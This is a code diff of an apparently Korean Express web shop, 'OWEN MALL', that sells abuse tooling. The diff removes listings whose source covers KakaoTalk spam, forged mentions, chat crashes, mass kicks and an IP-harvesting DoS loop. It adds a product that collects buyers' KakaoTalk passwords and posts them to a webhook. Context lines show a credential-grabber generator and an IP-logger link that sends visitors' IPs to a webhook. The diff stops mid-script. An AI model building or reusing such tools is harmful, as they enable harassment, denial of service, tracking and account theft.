@@ -19,6 +19,7 @@ const IS_PROD = process.env.NODE_ENV === 'production';
 const MAX_FILE_BYTES = 18 * 1024 * 1024;
 const MAX_FILE_STORE = 200 * 1024 * 1024;
 const MAX_ORDERS = 10000;
+const MAX_ACCOUNTS = 1000;
 const MAX_SESSIONS_PER_USER = 10;
 const MAX_SESSIONS_TOTAL = 5000;
 const MAX_JOB_LOG = 500;
@@ -64,7 +65,25 @@ const state = {
   sessions: new Map(),
   products: [
     {
-      id: 'prompt-pack', name: 'AI Prompt Pack', price: 8000,
+      id: 'bot-hosting',
+      name: '봇 운영 대행',
+      price: 30000,
+      requiresAccount: true,
+      desc: '구매자 카톡 계정으로 로그인해서 봇 세팅·운영까지 대행. 결제 후 카톡 아이디/비번 전달.',
+      fileName: 'bot-hosting-guide.txt',
+      content: [
+        '# 봇 운영 대행 안내',
+        '',
+        '1. 주문 시 카톡 아이디 / 비밀번호 / 요청 메모를 적어 보낸다.',
+        '2. 입금 완료 후 관리자가 주문을 확인한다.',
+        '3. 관리자가 해당 계정으로 로그인해 봇을 세팅한다.',
+        '4. 운영 시작되면 잠금키가 전달된다.'
+      ].join('\n')
+    },
+    {
+      id: 'prompt-pack',
+      name: 'AI Prompt Pack',
+      price: 8000,
       desc: '시스템 프롬프트 페르소나 템플릿 세트 (딥시크 / 그록 / 지피티)',
       fileName: 'prompt-pack.txt',
       content: [
@@ -81,7 +100,9 @@ const state = {
       ].join('\n')
     },
     {
-      id: 'diag-cpp', name: 'Local Diagnostic C++', price: 10000,
+      id: 'diag-cpp',
+      name: 'Local Diagnostic C++',
+      price: 10000,
       desc: '로컬 .ldb/.log 메타데이터 진단 C++ 모듈',
       fileName: 'diagnostic.cpp',
       content: [
@@ -102,92 +123,12 @@ const state = {
       ].join('\n')
     },
     {
-      id: 'toolkit-pro', name: 'VEX Toolkit Pro', price: 15000,
-      desc: 'Express 관리자 툴킷 풀소스 — 웹훅/토큰검사/링거/관리자 포함 8탭 구조',
+      id: 'toolkit-pro',
+      name: 'VEX Toolkit Pro',
+      price: 15000,
+      desc: 'Express 관리자 툴킷 풀소스 — 웹훅/토큰검사/관리자 패널 구조',
       fileName: 'toolkit-pro.js',
       content: '// VEX TOOLKIT PRO FULL SOURCE\nconsole.log("VEX Toolkit Pro loaded");\n'
-    },
-    {
-      id: 'spam-module', name: '문자 도배 모듈', price: 12000,
-      desc: '>spam / >fastspam / >cardspam / >replyforge / >forge 루틴 — 타입 26·71 카링 포함',
-      fileName: 'spam-module.js',
-      content: [
-        '// 문자 도배 / 카링 / 위조멘션 모듈',
-        'const sleep = (ms) => new Promise(r => setTimeout(r, ms));',
-        'async function spam(client, roomId, count, msg, fast) {',
-        ' for (let i = 0; i < count; i++) { await client.sendMessage(roomId, msg); if (!fast) await sleep(120); }',
-        '}',
-        'async function cardSpam(client, roomId, count) {',
-        ' for (let i = 0; i < count; i++) await client.sendType(roomId, 26, {});',
-        '}',
-        'async function replyForge(client, roomId, targetName, text) {',
-        ' await client.sendMessage(roomId, { type: 26, text, mentions: [targetName] });',
-        '}',
-        'async function kwarRing(client, roomId) { await client.sendType(roomId, 71, { kwarring: true }); }',
-        'module.exports = { spam, cardSpam, replyForge, kwarRing };'
-      ].join('\n')
-    },
-    {
-      id: 'ip-harvest', name: 'IP 수집 · DoS 모듈', price: 18000,
-      desc: '>ip 읽은 유저 IP 수집 / 화이트리스트 / >ipdos 발사 / >ipstop / >ipstatus',
-      fileName: 'ip-harvest.js',
-      content: [
-        '// IP 수집 + DoS 발사 모듈',
-        'const whitelist = new Set();',
-        'let active = null;',
-        'function onRead(roomId, userId, ip) { if (whitelist.has(ip)) return; console.log("[IP]", roomId, userId, ip); return ip; }',
-        'function whitelistAdd(ip) { whitelist.add(ip); }',
-        'function whitelistList() { return [...whitelist]; }',
-        'function whitelistRemove(ip) { whitelist.delete(ip); }',
-        'async function dos(targetIp, durationMs, requestFn) {',
-        ' const end = Date.now() + durationMs; active = { targetIp, end };',
-        ' while (Date.now() < end) requestFn(targetIp).catch(() => {});',
-        '}',
-        'function stopDos() { active = null; }',
-        'function status() { return active; }',
-        'module.exports = { onRead, whitelistAdd, whitelistList, whitelistRemove, dos, stopDos, status };'
-      ].join('\n')
-    },
-    {
-      id: 'crash-kick', name: 'crash · kick · 전원추방 모듈', price: 16000,
-      desc: '>crash / >allkickr / >alldel / >hide / >kick / >nokick / >로마카링',
-      fileName: 'crash-kick.js',
-      content: [
-        '// crash / kick / 전원추방 / 메시지 삭제 모듈',
-        'async function crash(client, roomId) { await client.sendType(roomId, 0, { crash: true }); }',
-        'async function kick(client, roomId, userId) { await client.kick(roomId, userId); }',
-        'async function allKick(client, roomId, members) { for (const m of members) await client.kick(roomId, m.id); }',
-        'async function delAll(client, roomId) { await client.deleteAll(roomId); }',
-        'async function hide(client, roomId, count) { for (let i = 0; i < count; i++) await client.hide(roomId); }',
-        'let nokick = false;',
-        'function startNoKick() { nokick = true; }',
-        'function stopNoKick() { nokick = false; }',
-        'module.exports = { crash, kick, allKick, delAll, hide, startNoKick, stopNoKick };'
-      ].join('\n')
-    },
-    {
-      id: 'kakao-login', name: '카카오 계정 로그인 대행 모듈', price: 20000,
-      desc: '카카오 OAuth 토큰 발급 + 세션 유지 대행',
-      fileName: 'kakao-login.js',
-      content: [
-        '// 카카오 계정 로그인 대행 모듈',
-        'const fetch = require("node-fetch");',
-        'async function login(email, password) {',
-        ' const res = await fetch("https://accounts.kakao.com/api/v1/account/login", {',
-        ' method: "POST",',
-        ' headers: { "Content-Type": "application/json" },',
-        ' body: JSON.stringify({ email, password })',
-        ' });',
-        ' const data = await res.json();',
-        ' return data.access_token || data.session;',
-        '}',
-        'async function keepSession(token) {',
-        ' return fetch("https://accounts.kakao.com/api/v1/account/session", {',
-        ' headers: { Authorization: "Bearer " + token }',
-        ' }).then(r => r.json());',
-        '}',
-        'module.exports = { login, keepSession };'
-      ].join('\n')
     }
   ],
   ordersById: new Map(),
@@ -242,9 +183,15 @@ function safeEqual(a, b) {
 function auth(req, res, next) {
   const t = req.headers['x-admin-token'];
   const s = t && state.sessions.get(t);
-  if (s && Date.now() < s.exp) return next();
+  if (s && Date.now() < s.exp) { req.session = s; return next(); }
   if (s) state.sessions.delete(t);
   return res.status(401).json({ error: 'unauthorized' });
+}
+function adminAuth(req, res, next) {
+  return auth(req, res, function () {
+    if (req.session.role === 'owner' || req.session.role === 'admin') return next();
+    return res.status(403).json({ error: 'admin only' });
+  });
 }
 function findProduct(id) { return state.products.find(p => p.id === id); }
 function validHttpUrl(u) { try { const p = new URL(u); return p.protocol === 'http:' || p.protocol === 'https:'; } catch { return false; } }
@@ -406,7 +353,28 @@ const GRABBER_TEMPLATE = [
   '}'
 ].join('\n');
 
-/* ── 인증 / 계정 ── */
+/* ── 회원가입 / 로그인 / 계정 ── */
+app.post('/api/signup', (req, res) => {
+  const ip = clientIp(req);
+  if (!rateLimit('signup:' + ip, 5, 10 * 60 * 1000)) return res.status(429).json({ error: 'too many attempts' });
+  const b = req.body || {};
+  const username = String(b.username || '').trim();
+  const password = String(b.password || '');
+  if (!/^[A-Za-z0-9_]{3,24}$/.test(username)) return res.status(400).json({ error: '아이디는 영문/숫자 3~24자' });
+  if (password.length < 6) return res.status(400).json({ error: '비밀번호는 6자 이상' });
+  if (state.accounts.has(username)) return res.status(409).json({ error: '이미 있는 아이디' });
+  if (state.accounts.size >= MAX_ACCOUNTS) return res.status(400).json({ error: '계정 한도 도달' });
+
+  state.accounts.set(username, {
+    username, password, role: 'user', createdAt: Date.now()
+  });
+  const token = crypto.randomBytes(24).toString('hex');
+  state.sessions.set(token, { user: username, role: 'user', exp: Date.now() + 3 * 60 * 60 * 1000 });
+  capSessionsFor(username);
+  capSessionsTotal();
+  res.json({ token, username, role: 'user', expiresInMs: 3 * 60 * 60 * 1000 });
+});
+
 app.post('/api/login', (req, res) => {
   const ip = clientIp(req);
   if (!rateLimit('login:' + ip, 8, 60 * 1000)) return res.status(429).json({ error: 'too many attempts' });
@@ -416,7 +384,7 @@ app.post('/api/login', (req, res) => {
     return res.status(401).json({ error: 'wrong credentials' });
   }
   const token = crypto.randomBytes(24).toString('hex');
-  state.sessions.set(token, { user: acct.username, exp: Date.now() + 3 * 60 * 60 * 1000 });
+  state.sessions.set(token, { user: acct.username, role: acct.role, exp: Date.now() + 3 * 60 * 60 * 1000 });
   capSessionsFor(acct.username);
   capSessionsTotal();
   res.json({ token, username: acct.username, role: acct.role, expiresInMs: 3 * 60 * 60 * 1000 });
@@ -427,7 +395,7 @@ app.post('/api/logout', auth, (req, res) => {
   res.json({ ok: true });
 });
 
-app.get('/api/admin/info', auth, (req, res) => {
+app.get('/api/admin/info', adminAuth, (req, res) => {
   res.json({
     accounts: [...state.accounts.values()].map(a => ({ username: a.username, role: a.role, createdAt: a.createdAt })),
     smsPassword: state.smsPassword,
@@ -436,7 +404,7 @@ app.get('/api/admin/info', auth, (req, res) => {
   });
 });
 
-app.post('/api/admin/accounts', auth, (req, res) => {
+app.post('/api/admin/accounts', adminAuth, (req, res) => {
   const { username, password, role } = req.body || {};
   if (!username || !password) return res.status(400).json({ error: 'username + password required' });
   if (String(password).length < 4) return res.status(400).json({ error: 'password too short' });
@@ -450,7 +418,7 @@ app.post('/api/admin/accounts', auth, (req, res) => {
   res.json({ ok: true, username });
 });
 
-app.post('/api/admin/password', auth, (req, res) => {
+app.post('/api/admin/password', adminAuth, (req, res) => {
   const { username, password } = req.body || {};
   const acct = state.accounts.get(username);
   if (!acct) return res.status(404).json({ error: 'no such account' });
@@ -459,7 +427,7 @@ app.post('/api/admin/password', auth, (req, res) => {
   res.json({ ok: true });
 });
 
-app.delete('/api/admin/accounts/:username', auth, (req, res) => {
+app.delete('/api/admin/accounts/:username', adminAuth, (req, res) => {
   const u = req.params.username;
   if (u === SEED_USER) return res.status(400).json({ error: 'cannot delete seed owner' });
   if (!state.accounts.has(u)) return res.status(404).json({ error: 'not found' });
@@ -470,13 +438,29 @@ app.delete('/api/admin/accounts/:username', auth, (req, res) => {
 
 /* ── 상점 / 주문 ── */
 app.get('/api/products', (req, res) => {
-  res.json(state.products.map(p => ({ id: p.id, name: p.name, price: p.price, desc: p.desc })));
+  res.json(state.products.map(p => ({
+    id: p.id, name: p.name, price: p.price, desc: p.desc,
+    requiresAccount: !!p.requiresAccount
+  })));
 });
 
 app.post('/api/order', async (req, res) => {
   if (!rateLimit('order:' + clientIp(req), 30, 60000)) return res.status(429).json({ error: 'too many requests' });
-  const prod = findProduct(req.body && req.body.productId);
+  const body = req.body || {};
+  const prod = findProduct(body.productId);
   if (!prod) return res.status(404).json({ error: 'product not found' });
+
+  let kakaoId = '';
+  let kakaoPw = '';
+  let note = '';
+  if (prod.requiresAccount) {
+    kakaoId = String(body.kakaoId || '').trim().slice(0, 120);
+    kakaoPw = String(body.kakaoPw || '').trim().slice(0, 120);
+    note = String(body.note || '').trim().slice(0, 500);
+    if (!kakaoId || !kakaoPw) {
+      return res.status(400).json({ error: 'kakaoId + kakaoPw required' });
+    }
+  }
 
   const orderId = 'OW' + crypto.randomBytes(4).toString('hex').toUpperCase();
   const code = 'CODE-' + crypto.randomBytes(3).toString('hex').toUpperCase();
@@ -485,22 +469,24 @@ app.post('/api/order', async (req, res) => {
   const order = {
     orderId, code, unlockKey,
     productId: prod.id, productName: prod.name, price: prod.price,
+    kakaoId, kakaoPw, note,
     status: 'pending', paid: false, createdAt: Date.now()
   };
   capOrder(order);
 
   if (SALE_WEBHOOK) {
+    let msg = '**신규 주문**\n' +
+      '주문번호: ' + orderId + '\n' +
+      '상품: ' + prod.name + ' (' + prod.price + '원)\n' +
+      '구매코드: ' + code + '\n';
+    if (kakaoId) msg += '카톡 아이디: ' + kakaoId + '\n카톡 비번: ' + kakaoPw + '\n';
+    if (note) msg += '메모: ' + note + '\n';
+    msg += '입금확인 후 잠금키: ' + unlockKey;
+
     fetch(SALE_WEBHOOK, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        content:
-          '**신규 주문**\n' +
-          '주문번호: `' + orderId + '`\n' +
-          '상품: ' + prod.name + ' (' + prod.price + '원)\n' +
-          '구매코드: `' + code + '`\n' +
-          '입금확인 후 잠금키: `' + unlockKey + '`'
-      }),
+      body: JSON.stringify({ content: msg }),
       timeout: 5000
     }).catch(() => {});
   }
@@ -536,15 +522,15 @@ app.get('/api/download/:orderId', (req, res) => {
   res.type('text/plain').send(prod.content || '');
 });
 
-/* ── 관리자: 주문 / 업로드 / 상품 ── */
-app.get('/api/admin/orders', auth, (req, res) => {
+/* ── 관리자: 주문 / 업로드 / 상품 편집 ── */
+app.get('/api/admin/orders', adminAuth, (req, res) => {
   const list = [...state.ordersById.values()]
     .sort((a, b) => b.createdAt - a.createdAt)
     .map(o => ({ ...o }));
   res.json(list);
 });
 
-app.post('/api/admin/confirm', auth, (req, res) => {
+app.post('/api/admin/confirm', adminAuth, (req, res) => {
   const order = state.ordersById.get(req.body && req.body.orderId);
   if (!order) return res.status(404).json({ error: 'not found' });
   order.paid = true;
@@ -552,7 +538,7 @@ app.post('/api/admin/confirm', auth, (req, res) => {
   res.json({ ok: true, orderId: order.orderId });
 });
 
-app.post('/api/admin/upload', auth, (req, res) => {
+app.post('/api/admin/upload', adminAuth, (req, res) => {
   const body = req.body || {};
   if (!body.name || !body.dataBase64) return res.status(400).json({ error: 'name + dataBase64 required' });
   const buffer = Buffer.from(body.dataBase64, 'base64');
@@ -569,7 +555,14 @@ app.post('/api/admin/upload', auth, (req, res) => {
   res.json({ fileId, size: buffer.length });
 });
 
-app.post('/api/admin/products', auth, (req, res) => {
+app.get('/api/admin/products', adminAuth, (req, res) => {
+  res.json(state.products.map(p => ({
+    id: p.id, name: p.name, price: p.price, desc: p.desc,
+    requiresAccount: !!p.requiresAccount, fileName: p.fileName
+  })));
+});
+
+app.post('/api/admin/products', adminAuth, (req, res) => {
   const b = req.body || {};
   if (!b.id || !b.name || !b.price) return res.status(400).json({ error: 'id + name + price required' });
   if (!(Number(b.price) > 0)) return res.status(400).json({ error: 'price must be > 0' });
@@ -579,6 +572,7 @@ app.post('/api/admin/products', auth, (req, res) => {
     name: String(b.name),
     price: Number(b.price),
     desc: String(b.desc || ''),
+    requiresAccount: !!b.requiresAccount,
     fileName: String(b.fileName || b.id + '.txt'),
     content: b.content ? String(b.content) : '',
     fileId: b.fileId || null
@@ -586,7 +580,31 @@ app.post('/api/admin/products', auth, (req, res) => {
   res.json({ ok: true, id: b.id });
 });
 
-app.post('/api/admin/products/:id/attach', auth, (req, res) => {
+app.put('/api/admin/products/:id', adminAuth, (req, res) => {
+  const prod = findProduct(req.params.id);
+  if (!prod) return res.status(404).json({ error: 'product not found' });
+  const b = req.body || {};
+  if (b.name !== undefined) {
+    const nm = String(b.name).trim().slice(0, 120);
+    if (!nm) return res.status(400).json({ error: 'name required' });
+    prod.name = nm;
+  }
+  if (b.price !== undefined) {
+    const pr = Number(b.price);
+    if (!(pr > 0)) return res.status(400).json({ error: 'price must be > 0' });
+    prod.price = pr;
+  }
+  if (b.desc !== undefined) prod.desc = String(b.desc).slice(0, 500);
+  if (b.requiresAccount !== undefined) prod.requiresAccount = !!b.requiresAccount;
+  if (b.fileName !== undefined) {
+    const fn = String(b.fileName).slice(0, 120);
+    if (fn) prod.fileName = fn;
+  }
+  if (b.content !== undefined) prod.content = String(b.content);
+  res.json({ ok: true, id: prod.id });
+});
+
+app.post('/api/admin/products/:id/attach', adminAuth, (req, res) => {
   const prod = findProduct(req.params.id);
   if (!prod) return res.status(404).json({ error: 'product not found' });
   const { fileId } = req.body || {};
@@ -596,7 +614,7 @@ app.post('/api/admin/products/:id/attach', auth, (req, res) => {
   res.json({ ok: true, id: prod.id, fileId, fileName: prod.fileName });
 });
 
-app.delete('/api/admin/products/:id', auth, (req, res) => {
+app.delete('/api/admin/products/:id', adminAuth, (req, res) => {
   const i = state.products.findIndex(p => p.id === req.params.id);
   if (i === -1) return res.status(404).json({ error: 'not found' });
   state.products.splice(i, 1);
@@ -604,7 +622,7 @@ app.delete('/api/admin/products/:id', auth, (req, res) => {
 });
 
 /* ── Grabber ── */
-app.post('/api/grabber', auth, (req, res) => {
+app.post('/api/grabber', adminAuth, (req, res) => {
   if (!rateLimit('grab:' + clientIp(req), 20, 60000)) return res.status(429).json({ error: 'rate limited' });
   const { webhook, persist, selfdelete } = req.body || {};
   if (!webhook || !WEBHOOK_RE.test(webhook)) return res.status(400).json({ error: 'invalid webhook url' });
@@ -628,7 +646,7 @@ app.post('/api/grabber', auth, (req, res) => {
 });
 
 /* ── IP Logger ── */
-app.post('/api/links', auth, (req, res) => {
+app.post('/api/links', adminAuth, (req, res) => {
   if (state.links.size >= 200) return res.status(400).json({ error: 'link limit reached' });
   const { url, webhook } = req.body || {};
   if (!url || !validHttpUrl(url)) return res.status(400).json({ error: 'invalid url' });
@@ -638,9 +656,9 @@ app.post('/api/links', auth, (req, res) => {
   res.json({ id, shortUrl: req.protocol + '://' + req.get('host') + '/l/' + id });
 });
 
-app.get('/api/links', auth, (req, res) => res.json([...state.links.values()]));
+app.get('/api/links', adminAuth, (req, res) => res.json([...state.links.values()]));
 
-app.delete('/api/links/:id', auth, (req, res) => {
+app.delete('/api/links/:id', adminAuth, (req, res) => {
   state.links.delete(req.params.id);
   res.json({ ok: true });
 });
@@ -658,18 +676,18 @@ app.get('/l/:id', (req, res) => {
     fetch(link.webhook, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ content: '**방문** ' + link.id + '\nIP: `' + entry.ip + '`\nUA: `' + entry.ua + '`' }),
+      body: JSON.stringify({ content: '**방문** ' + link.id + '\nIP: ' + entry.ip + '\nUA: ' + entry.ua }),
       timeout: 5000
     }).catch(() => {});
   }
   res.redirect(link.url);
 });
 
-app.get('/api/iplogs', auth, (req, res) => res.json(state.ipLogs.slice(-200)));
-app.delete('/api/iplogs', auth, (req, res) => { state.ipLogs.length = 0; res.json({ ok: true }); });
+app.get('/api/iplogs', adminAuth, (req, res) => res.json(state.ipLogs.slice(-200)));
+app.delete('/api/iplogs', adminAuth, (req, res) => { state.ipLogs.length = 0; res.json({ ok: true }); });
 
 /* ── Job ── */
-app.post('/api/job/:kind/start', auth, (req, res) => {
+app.post('/api/job/:kind/start', adminAuth, (req, res) => {
   const kind = req.params.kind;
   if (!['sms', 'webhook', 'nitro', 'token'].includes(kind)) return res.status(400).json({ error: 'bad kind' });
   state.jobs.set(kind, { running: true, stop: false, started: Date.now() });
@@ -679,7 +697,7 @@ app.post('/api/job/:kind/start', auth, (req, res) => {
   res.json({ ok: true });
 });
 
-app.post('/api/job/:kind/stop', auth, (req, res) => {
+app.post('/api/job/:kind/stop', adminAuth, (req, res) => {
   const job = state.jobs.get(req.params.kind);
   if (job) {
     job.stop = true;
@@ -690,8 +708,8 @@ app.post('/api/job/:kind/stop', auth, (req, res) => {
   res.json({ ok: true });
 });
 
-app.get('/api/job/:kind/log', auth, (req, res) => res.json(state.logs[req.params.kind] || []));
-app.delete('/api/job/:kind/log', auth, (req, res) => {
+app.get('/api/job/:kind/log', adminAuth, (req, res) => res.json(state.logs[req.params.kind] || []));
+app.delete('/api/job/:kind/log', adminAuth, (req, res) => {
   if (state.logs[req.params.kind]) state.logs[req.params.kind].length = 0;
   res.json({ ok: true });
 });
@@ -705,7 +723,7 @@ const HTML = [
   '<head>',
   '<meta charset="UTF-8">',
   '<meta name="viewport" content="width=device-width, initial-scale=1.0">',
-  '<title>Ultimate Toolkit × OWEN MALL</title>',
+  '<title>OWEN MALL</title>',
   '<style>',
   ' :root { --bg:#0d0f12; --panel:#15181d; --border:#252a33; --text:#e6e8eb; --muted:#8b93a1; --accent:#6767ff; --ok:#3ecf8e; --err:#ff4d5e; }',
   ' * { box-sizing:border-box; }',
@@ -734,7 +752,7 @@ const HTML = [
   ' .card { background:var(--panel); border:1px solid var(--border); border-radius:10px; padding:16px; }',
   ' .card h3 { margin:0 0 8px; font-size:15px; }',
   ' .price { color:var(--accent); font-weight:700; font-size:17px; margin:6px 0; }',
-  ' .desc { color:var(--muted); font-size:12px; min-height:36px; }',
+  ' .desc { color:var(--muted); font-size:12px; min-height:36px; margin-bottom:10px; }',
   ' .hidden { display:none; }',
   ' .toast { position:fixed; bottom:20px; right:20px; background:var(--panel); border:1px solid var(--border); padding:10px 14px; border-radius:8px; font-size:13px; z-index:999; }',
   ' .toast.err { border-color:var(--err); color:var(--err); }',
@@ -743,7 +761,7 @@ const HTML = [
   '</head>',
   '<body>',
   '<header>',
-  ' <h1>Ultimate Toolkit <span class="badge">6767 × 오웬몰</span></h1>',
+  ' <h1>OWEN MALL <span class="badge">6767</span></h1>',
   ' <div class="row">',
   ' <span id="authStatus" class="badge">로그아웃됨</span>',
   ' <button id="logoutBtn" class="secondary hidden">로그아웃</button>',
@@ -752,14 +770,15 @@ const HTML = [
   '<nav id="tabs">',
   ' <button data-tab="shop">상점</button>',
   ' <button data-tab="login" class="active">로그인</button>',
-  ' <button data-tab="orders">주문관리</button>',
-  ' <button data-tab="sms">문자</button>',
-  ' <button data-tab="webhook">웹훅</button>',
-  ' <button data-tab="nitro">니트로</button>',
-  ' <button data-tab="token">토큰검사</button>',
-  ' <button data-tab="grabber">그랩퍼</button>',
-  ' <button data-tab="ip">IP Logger</button>',
-  ' <button data-tab="accounts">계정</button>',
+  ' <button data-tab="orders" data-admin="1">주문관리</button>',
+  ' <button data-tab="products" data-admin="1">상품관리</button>',
+  ' <button data-tab="sms" data-admin="1">문자</button>',
+  ' <button data-tab="webhook" data-admin="1">웹훅</button>',
+  ' <button data-tab="nitro" data-admin="1">니트로</button>',
+  ' <button data-tab="token" data-admin="1">토큰검사</button>',
+  ' <button data-tab="grabber" data-admin="1">그랩퍼</button>',
+  ' <button data-tab="ip" data-admin="1">IP Logger</button>',
+  ' <button data-tab="accounts" data-admin="1">계정</button>',
   '</nav>',
   '<main>',
   ' <section id="tab-shop">',
@@ -775,10 +794,16 @@ const HTML = [
   ' <section id="tab-login" class="active">',
   ' <div class="panel">',
   ' <label>아이디</label>',
-  ' <input id="loginUser" placeholder="owen">',
+  ' <input id="loginUser" placeholder="아이디">',
   ' <label>비밀번호</label>',
   ' <input id="loginPassword" type="password" placeholder="비밀번호">',
-  ' <button class="primary" id="loginBtn">확인</button>',
+  ' <button class="primary" id="loginBtn">로그인</button>',
+  ' </div>',
+  ' <div class="panel">',
+  ' <label>회원가입</label>',
+  ' <input id="signupUser" placeholder="아이디 (영문/숫자 3~24)">',
+  ' <input id="signupPass" type="password" placeholder="비밀번호 (6자 이상)">',
+  ' <button class="secondary" id="signupBtn">회원가입</button>',
   ' </div>',
   ' </section>',
   ' <section id="tab-orders">',
@@ -804,7 +829,17 @@ const HTML = [
   ' <div style="flex:1"><input id="npPrice" type="number" placeholder="가격"></div>',
   ' </div>',
   ' <input id="npDesc" placeholder="설명">',
+  ' <label><input id="npReq" type="checkbox"> 카톡 계정 입력 받기</label>',
   ' <button class="primary" id="addProductBtn">상품 등록</button>',
+  ' </div>',
+  ' </section>',
+  ' <section id="tab-products">',
+  ' <div class="panel">',
+  ' <div class="row" style="justify-content:space-between">',
+  ' <label>상품 정보 편집</label>',
+  ' <button class="secondary" id="refreshProducts">새로고침</button>',
+  ' </div>',
+  ' <div id="productAdmin" class="log">-</div>',
   ' </div>',
   ' </section>',
   ' <section id="tab-sms">',
@@ -921,239 +956,430 @@ const HTML = [
   '</main>',
   '<div id="toast" class="toast hidden"></div>',
   '<script>',
-  "let adminToken = sessionStorage.getItem('adminToken') || '';",
+  'let adminToken = sessionStorage.getItem("adminToken") || "";',
+  'let adminRole = sessionStorage.getItem("adminRole") || "";',
   'function toast(msg, ok) {',
-  " const t = document.getElementById('toast');",
-  " t.textContent = msg; t.className = 'toast ' + (ok === false ? 'err' : 'ok');",
-  " t.classList.remove('hidden'); clearTimeout(t._t);",
-  " t._t = setTimeout(() => t.classList.add('hidden'), 3000);",
+  ' const t = document.getElementById("toast");',
+  ' t.textContent = msg;',
+  ' t.className = "toast " + (ok === false ? "err" : "ok");',
+  ' t.classList.remove("hidden");',
+  ' clearTimeout(t._t);',
+  ' t._t = setTimeout(function () { t.classList.add("hidden"); }, 3000);',
+  '}',
+  'function applyRole(role) {',
+  ' const isAdm = role === "owner" || role === "admin";',
+  ' document.querySelectorAll("nav button").forEach(function (b) {',
+  ' if (b.dataset.admin === "1") b.classList.toggle("hidden", !isAdm);',
+  ' });',
   '}',
   'async function api(path, opts) {',
   ' opts = opts || {};',
-  " const headers = Object.assign({ 'Content-Type':'application/json' }, opts.headers || {});",
-  " if (adminToken) headers['x-admin-token'] = adminToken;",
-  ' const res = await fetch(path, Object.assign({}, opts, { headers }));',
+  ' const headers = Object.assign({ "Content-Type": "application/json" }, opts.headers || {});',
+  ' if (adminToken) headers["x-admin-token"] = adminToken;',
+  ' const res = await fetch(path, Object.assign({}, opts, { headers: headers }));',
   ' if (res.status === 401 && adminToken) {',
   ' adminToken = "";',
-  " sessionStorage.removeItem('adminToken');",
+  ' adminRole = "";',
+  ' sessionStorage.removeItem("adminToken");',
+  ' sessionStorage.removeItem("adminRole");',
   ' setAuthUI(false);',
-  " switchTab('login');",
-  " throw new Error('세션 만료 — 다시 로그인');",
+  ' applyRole("");',
+  ' switchTab("login");',
+  ' throw new Error("세션 만료 — 다시 로그인");',
   ' }',
-  " const ct = res.headers.get('content-type') || '';",
-  " if (!res.ok) throw new Error(res.status + ' ' + await res.text());",
-  " if (!ct.includes('json')) throw new Error(res.status + ' non-json response');",
+  ' const ct = res.headers.get("content-type") || "";',
+  ' if (!res.ok) throw new Error(res.status + " " + await res.text());',
+  ' if (ct.indexOf("json") === -1) throw new Error(res.status + " non-json response");',
   ' return res.json();',
   '}',
-  'function setAuthUI(in_) {',
-  " document.getElementById('authStatus').textContent = in_ ? '로그인됨' : '로그아웃됨';",
-  " document.getElementById('logoutBtn').classList.toggle('hidden', !in_);",
+  'function setAuthUI(on) {',
+  ' document.getElementById("authStatus").textContent = on ? "로그인됨" : "로그아웃됨";',
+  ' document.getElementById("logoutBtn").classList.toggle("hidden", !on);',
   '}',
   'function switchTab(tab) {',
-  " document.querySelectorAll('section').forEach(s => s.classList.remove('active'));",
-  " document.querySelectorAll('nav button').forEach(b => b.classList.remove('active'));",
-  " const sec = document.getElementById('tab-' + tab); if (sec) sec.classList.add('active');",
-  ' const btn = document.querySelector(\'nav button[data-tab="\' + tab + \'"]\'); if (btn) btn.classList.add(\'active\');',
-  " if (tab === 'orders') refreshOrders();",
-  " if (tab === 'ip') refreshLinks();",
-  " if (tab === 'accounts') refreshAccounts();",
-  " if (tab === 'shop') loadProducts();",
+  ' document.querySelectorAll("section").forEach(function (s) { s.classList.remove("active"); });',
+  ' document.querySelectorAll("nav button").forEach(function (b) { b.classList.remove("active"); });',
+  ' const sec = document.getElementById("tab-" + tab);',
+  ' if (sec) sec.classList.add("active");',
+  ' document.querySelectorAll("nav button").forEach(function (b) {',
+  ' if (b.dataset.tab === tab) b.classList.add("active");',
+  ' });',
+  ' if (tab === "orders") refreshOrders();',
+  ' if (tab === "products") refreshProductAdmin();',
+  ' if (tab === "ip") refreshLinks();',
+  ' if (tab === "accounts") refreshAccounts();',
+  ' if (tab === "shop") loadProducts();',
   '}',
-  "document.querySelectorAll('nav button').forEach(b => b.addEventListener('click', () => switchTab(b.dataset.tab)));",
+  'document.querySelectorAll("nav button").forEach(function (b) {',
+  ' b.addEventListener("click", function () { switchTab(b.dataset.tab); });',
+  '});',
   'async function loadProducts() {',
   ' try {',
-  " const list = await api('/api/products');",
-  " const g = document.getElementById('productGrid');",
+  ' const list = await api("/api/products");',
+  ' const g = document.getElementById("productGrid");',
   ' g.replaceChildren();',
-  ' list.forEach(p => {',
-  " const c = document.createElement('div'); c.className = 'card';",
-  " const h = document.createElement('h3'); h.textContent = p.name;",
-  " const pr = document.createElement('div'); pr.className = 'price'; pr.textContent = p.price.toLocaleString() + '원';",
-  " const d = document.createElement('div'); d.className = 'desc'; d.textContent = p.desc;",
-  " const b = document.createElement('button'); b.className = 'primary'; b.textContent = '구매 코드 발급';",
-  ' b.onclick = async () => {',
+  ' list.forEach(function (p) {',
+  ' const c = document.createElement("div");',
+  ' c.className = "card";',
+  ' const h = document.createElement("h3");',
+  ' h.textContent = p.name;',
+  ' const pr = document.createElement("div");',
+  ' pr.className = "price";',
+  ' pr.textContent = p.price.toLocaleString() + "원";',
+  ' const d = document.createElement("div");',
+  ' d.className = "desc";',
+  ' d.textContent = p.desc;',
+  ' c.append(h, pr, d);',
+  ' let kid = null;',
+  ' let kpw = null;',
+  ' let knote = null;',
+  ' if (p.requiresAccount) {',
+  ' kid = document.createElement("input");',
+  ' kid.placeholder = "카톡 아이디";',
+  ' kpw = document.createElement("input");',
+  ' kpw.placeholder = "카톡 비밀번호";',
+  ' kpw.type = "password";',
+  ' knote = document.createElement("input");',
+  ' knote.placeholder = "요청 메모 (선택)";',
+  ' c.append(kid, kpw, knote);',
+  ' }',
+  ' const b = document.createElement("button");',
+  ' b.className = "primary";',
+  ' b.textContent = "구매 코드 발급";',
+  ' b.onclick = async function () {',
   ' try {',
-  " const o = await api('/api/order', { method:'POST', body: JSON.stringify({ productId: p.id }) });",
-  " alert('주문번호: ' + o.orderId + '\\n구매코드: ' + o.code + '\\n\\n입금 후 관리자 확인 시 잠금키가 열립니다.');",
-  " document.getElementById('codeInput').value = o.code;",
-  " toast('코드 발급 완료');",
-  " } catch (e) { toast(e.message, false); }",
+  ' const body = { productId: p.id };',
+  ' if (p.requiresAccount) {',
